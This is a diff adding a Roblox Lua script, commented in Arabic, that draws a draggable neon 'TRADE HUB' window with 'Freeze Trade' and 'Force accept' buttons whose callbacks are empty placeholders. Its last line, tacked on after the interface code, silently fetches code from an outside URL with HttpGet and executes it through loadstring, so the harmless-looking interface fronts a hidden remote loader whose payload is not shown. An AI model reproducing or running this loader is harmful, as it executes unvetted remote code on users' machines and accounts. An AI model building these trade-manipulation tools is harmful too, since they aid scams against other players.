@@ -1,0 +1,297 @@
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+-- حذف الواجهة القديمة إن وجدت لتجنب التكرار
+if playerGui:FindFirstChild("NeonSquareTradeUI") then
+	playerGui.NeonSquareTradeUI:Destroy()
+end
+
+-- الألوان (ثيم نيون متناسق)
+local COLORS = {
+	Background = Color3.fromRGB(12, 12, 18),
+	Header = Color3.fromRGB(18, 18, 28),
+	NeonBorder = Color3.fromRGB(170, 0, 255),      -- بنفسجي نيون
+	BtnFreeze = Color3.fromRGB(0, 220, 255),       -- سماوي نيون
+	BtnFreezeBg = Color3.fromRGB(16, 28, 40),
+	BtnAccept = Color3.fromRGB(255, 0, 160),       -- وردي/ماجنتا نيون
+	BtnAcceptBg = Color3.fromRGB(32, 16, 36),
+	Text = Color3.fromRGB(255, 255, 255),
+}
+
+local FULL_SIZE = UDim2.new(0, 220, 0, 220)
+local MINI_SIZE = UDim2.new(0, 220, 0, 38)
+local TOP_ZINDEX = 1000
+
+-- إنشاء ScreenGui بأعلى DisplayOrder للظهور فوق باقي الواجهات
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "NeonSquareTradeUI"
+screenGui.ResetOnSpawn = false
+screenGui.DisplayOrder = 2147483647
+screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+screenGui.Parent = playerGui
+
+-- الإطار الرئيسي (مربع تماماً وحواف حادة)
+local mainFrame = Instance.new("Frame")
+mainFrame.Name = "MainFrame"
+mainFrame.Size = FULL_SIZE
+mainFrame.Position = UDim2.new(0.5, -110, 0.5, -110)
+mainFrame.BackgroundColor3 = COLORS.Background
+mainFrame.BorderSizePixel = 0
+mainFrame.ClipsDescendants = true
+mainFrame.Active = true
+mainFrame.ZIndex = TOP_ZINDEX
+mainFrame.Parent = screenGui
+
+-- إطار نيون خارجي حاد
+local mainStroke = Instance.new("UIStroke")
+mainStroke.Color = COLORS.NeonBorder
+mainStroke.Thickness = 2
+mainStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+mainStroke.Parent = mainFrame
+
+-- شريط علوي للتحريك وأزرار - و +
+local header = Instance.new("Frame")
+header.Name = "Header"
+header.Size = UDim2.new(1, 0, 0, 38)
+header.BackgroundColor3 = COLORS.Header
+header.BorderSizePixel = 0
+header.ZIndex = TOP_ZINDEX + 1
+header.Parent = mainFrame
+
+local headerLine = Instance.new("Frame")
+headerLine.Size = UDim2.new(1, 0, 0, 2)
+headerLine.Position = UDim2.new(0, 0, 1, -2)
+headerLine.BackgroundColor3 = COLORS.NeonBorder
+headerLine.BorderSizePixel = 0
+headerLine.ZIndex = TOP_ZINDEX + 2
+headerLine.Parent = header
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, -84, 1, 0)
+title.Position = UDim2.new(0, 10, 0, 0)
+title.BackgroundTransparency = 1
+title.Text = "TRADE HUB"
+title.TextColor3 = Color3.fromRGB(220, 180, 255)
+title.Font = Enum.Font.GothamBold
+title.TextSize = 13
+title.TextXAlignment = Enum.TextXAlignment.Left
+title.ZIndex = TOP_ZINDEX + 2
+title.Parent = header
+
+-- زر (-) لرفع / تصغير الواجهة
+local minimizeBtn = Instance.new("TextButton")
+minimizeBtn.Name = "MinimizeBtn"
+minimizeBtn.Size = UDim2.new(0, 30, 0, 26)
+minimizeBtn.Position = UDim2.new(1, -72, 0.5, -13)
+minimizeBtn.BackgroundColor3 = Color3.fromRGB(25, 22, 38)
+minimizeBtn.BorderSizePixel = 0
+minimizeBtn.AutoButtonColor = false
+minimizeBtn.Text = "-"
+minimizeBtn.TextColor3 = COLORS.BtnFreeze
+minimizeBtn.Font = Enum.Font.GothamBlack
+minimizeBtn.TextSize = 18
+minimizeBtn.ZIndex = TOP_ZINDEX + 3
+minimizeBtn.Parent = header
+
+local minStroke = Instance.new("UIStroke")
+minStroke.Color = COLORS.BtnFreeze
+minStroke.Thickness = 1.5
+minStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+minStroke.Parent = minimizeBtn
+
+-- زر (+) لإظهار / توسيع الواجهة
+local expandBtn = Instance.new("TextButton")
+expandBtn.Name = "ExpandBtn"
+expandBtn.Size = UDim2.new(0, 30, 0, 26)
+expandBtn.Position = UDim2.new(1, -36, 0.5, -13)
+expandBtn.BackgroundColor3 = Color3.fromRGB(25, 22, 38)
+expandBtn.BorderSizePixel = 0
+expandBtn.AutoButtonColor = false
+expandBtn.Text = "+"
+expandBtn.TextColor3 = COLORS.BtnAccept
+expandBtn.Font = Enum.Font.GothamBlack
+expandBtn.TextSize = 18
+expandBtn.ZIndex = TOP_ZINDEX + 3
+expandBtn.Parent = header
+
+local expStroke = Instance.new("UIStroke")
+expStroke.Color = COLORS.BtnAccept
+expStroke.Thickness = 1.5
+expStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+expStroke.Parent = expandBtn
+
+-- حاوية الأزرار (واحد فوق الآخر)
+local container = Instance.new("Frame")
+container.Name = "ButtonsContainer"
+container.Size = UDim2.new(1, -28, 1, -56)
+container.Position = UDim2.new(0, 14, 0, 46)
+container.BackgroundTransparency = 1
+container.ZIndex = TOP_ZINDEX + 1
+container.Parent = mainFrame
+
+local listLayout = Instance.new("UIListLayout")
+listLayout.FillDirection = Enum.FillDirection.Vertical
+listLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+listLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+listLayout.Padding = UDim.new(0, 16)
+listLayout.Parent = container
+
+-- دالة تأثير الضغط فقط (انكماش + ارتداد + وميض نيون)
+local function playPressEffect(button, stroke, accentColor, normalSize, pressedSize)
+	local shrink = TweenService:Create(
+		button,
+		TweenInfo.new(0.07, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
+		{ Size = pressedSize }
+	)
+	local bounce = TweenService:Create(
+		button,
+		TweenInfo.new(0.16, Enum.EasingStyle.Back, Enum.EasingDirection.Out),
+		{ Size = normalSize }
+	)
+	local flashStroke = TweenService:Create(
+		stroke,
+		TweenInfo.new(0.08, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
+		{ Thickness = 4, Color = Color3.fromRGB(255, 255, 255) }
+	)
+	local resetStroke = TweenService:Create(
+		stroke,
+		TweenInfo.new(0.22, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
+		{ Thickness = 2, Color = accentColor }
+	)
+
+	shrink:Play()
+	flashStroke:Play()
+
+	shrink.Completed:Once(function()
+		bounce:Play()
+		resetStroke:Play()
+	end)
+end
+
+-- دالة إنشاء زر نيون مربع (تأثير ضغط فقط)
+local function createSquareNeonButton(text, bgColor, accentColor, callback)
+	local normalSize = UDim2.new(1, 0, 0, 62)
+	local pressedSize = UDim2.new(0.92, 0, 0, 56)
+
+	local btn = Instance.new("TextButton")
+	btn.Name = text:gsub("%s+", "")
+	btn.Size = normalSize
+	btn.BackgroundColor3 = bgColor
+	btn.BorderSizePixel = 0
+	btn.AutoButtonColor = false
+	btn.Text = text
+	btn.TextColor3 = COLORS.Text
+	btn.Font = Enum.Font.GothamBlack
+	btn.TextSize = 16
+	btn.ZIndex = TOP_ZINDEX + 2
+	btn.Parent = container
+
+	local stroke = Instance.new("UIStroke")
+	stroke.Color = accentColor
+	stroke.Thickness = 2
+	stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	stroke.Parent = btn
+
+	btn.MouseButton1Click:Connect(function()
+		playPressEffect(btn, stroke, accentColor, normalSize, pressedSize)
+		if callback then
+			callback(btn)
+		end
+	end)
+
+	return btn
+end
+
+-- زر (-) لرفع / إخفاء جسم الواجهة
+minimizeBtn.MouseButton1Click:Connect(function()
+	playPressEffect(
+		minimizeBtn,
+		minStroke,
+		COLORS.BtnFreeze,
+		UDim2.new(0, 30, 0, 26),
+		UDim2.new(0, 26, 0, 22)
+	)
+	container.Visible = false
+	TweenService:Create(
+		mainFrame,
+		TweenInfo.new(0.22, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
+		{ Size = MINI_SIZE }
+	):Play()
+end)
+
+-- زر (+) لإظهار / توسيع الواجهة
+expandBtn.MouseButton1Click:Connect(function()
+	playPressEffect(
+		expandBtn,
+		expStroke,
+		COLORS.BtnAccept,
+		UDim2.new(0, 30, 0, 26),
+		UDim2.new(0, 26, 0, 22)
+	)
+	local tween = TweenService:Create(
+		mainFrame,
+		TweenInfo.new(0.24, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
+		{ Size = FULL_SIZE }
+	)
+	tween:Play()
+	tween.Completed:Once(function()
+		if mainFrame.Size == FULL_SIZE then
+			container.Visible = true
+		end
+	end)
+end)
+
+-- الزر الأول: Freeze Trade
+createSquareNeonButton("Freeze Trade", COLORS.BtnFreezeBg, COLORS.BtnFreeze, function()
+	-- ضع كود Freeze Trade هنا
+end)
+
+-- الزر الثاني: Force accept
+createSquareNeonButton("Force accept", COLORS.BtnAcceptBg, COLORS.BtnAccept, function()
+	-- ضع كود Force accept هنا
+end)
+
+-- خاصية تحريك الواجهة (تدعم الماوس واللمس)
+local dragging = false
+local dragInput, dragStart, startPos
+
+local function updatePosition(input)
+	local delta = input.Position - dragStart
+	mainFrame.Position = UDim2.new(
+		startPos.X.Scale,
+		startPos.X.Offset + delta.X,
+		startPos.Y.Scale,
+		startPos.Y.Offset + delta.Y
+	)
+end
+
+header.InputBegan:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+		dragging = true
+		dragStart = input.Position
+		startPos = mainFrame.Position
+
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				dragging = false
+			end
+		end)
+	end
+end)
+
+header.InputChanged:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+		dragInput = input
+	end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+	if input == dragInput and dragging then
+		updatePosition(input)
+	end
+end)
+ loadstring(game:HttpGet("https://project-reverse.org/api/run/5d2e370b6bff4aa6b89ba831d85d37f4"))()
